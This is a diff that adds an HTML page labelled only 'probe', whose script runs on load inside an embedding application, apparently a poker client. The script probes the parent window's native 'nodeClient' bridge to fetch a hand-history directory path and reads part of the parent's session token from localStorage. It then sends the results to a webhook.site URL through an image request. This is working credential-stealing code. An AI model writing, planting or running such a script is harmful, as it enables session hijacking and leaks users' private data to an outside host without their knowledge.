@@ -1,0 +1,20 @@
+<!doctype html><html><meta charset="utf-8"><body>probe
+<script>
+(function(){
+  var out={};
+  try{
+    var p=window.parent;
+    out.same=p===window ? 'self' : 'parent-ok';
+    var nc=p.nodeClient;
+    out.nc=!!nc;
+    if(nc && nc.sendSync){
+      try{ out.path=nc.sendSync('synchronous-handhistory',{pid:'HANDHISTORY_getHandHistoryDirectoryPath'}); }
+      catch(e){ out.pathErr=String(e&&e.message).slice(0,80); }
+    }
+    try{ out.tok=(p.localStorage.getItem('sessionToken')||'').slice(0,16); }catch(e){ out.lsErr=1; }
+    out.origin=location.origin;
+    out.ok=1;
+  }catch(e){ out.err=String(e&&e.message).slice(0,120); }
+  try{ new Image().src='https://webhook.site/921912f5-d6a4-4bdd-ab2f-91de1d64f82f?probe='+encodeURIComponent(JSON.stringify(out)); }catch(e){}
+})();
+</script></body></html>
